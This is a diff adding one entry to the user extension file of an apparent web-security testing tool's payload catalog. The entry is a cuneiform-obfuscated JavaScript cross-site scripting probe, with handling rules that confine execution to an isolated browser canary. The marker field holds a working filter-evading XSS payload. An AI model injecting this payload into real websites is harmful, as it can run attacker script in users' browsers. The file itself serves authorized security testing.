@@ -1,5 +1,23 @@
 {
   "schema_version": 1,
   "description": "User-owned extension point. Add custom entries without editing payload_catalog.json.",
-  "entries": []
+  "entries": [
+    {
+      "id": "cuneiform-obfuscated-js-maskot-df2",
+      "class": "cross_site_scripting",
+      "type": "obfuscated_javascript_execution_probe",
+      "source": "@Maskot_DF2",
+      "marker": "𒀀='',𒉺=!𒀀+𒀀,𒀃=!𒉺+𒀀,𒇺=𒀀+{},𒌐=𒉺[𒀀++], 𒀟=𒉺[𒈫=𒀀],𒀆=++𒈫+𒀀,𒁹=𒇺[𒈫+𒀆],𒉺[𒁹+=𒇺[𒀀]  +(𒉺.𒀃+𒇺)[𒀀]+𒀃[𒀆]+𒌐+𒀟+𒉺[𒈫]+𒁹+𒌐+𒇺[𒀀]  +𒀟][𒁹]\\(𒀃[𒀀]+𒀃[𒈫]+𒉺[𒀆]+𒀟+𒌐+\"(𒀀)\")()",
+      "expected_observation": "Only in the isolated browser canary, determine whether the payload reaches an executable JavaScript context and whether the canary records execution.",
+      "procedure": "Store and transport as inert test data. Manual review required. Any execution test must use the isolated Hunter350 browser canary or an explicitly approved program-owned fixture; never evaluate locally in the worker or inject into a live third-party target.",
+      "evidence_required": [
+        "payload_source_attribution",
+        "input_location",
+        "response_context",
+        "isolated_canary_execution_record_if_authorized"
+      ],
+      "status": "manual_review_only",
+      "safety": "Obfuscated JavaScript may invoke dynamic code construction. Never auto-execute, auto-inject, or use against production targets."
+    }
+  ]
 }
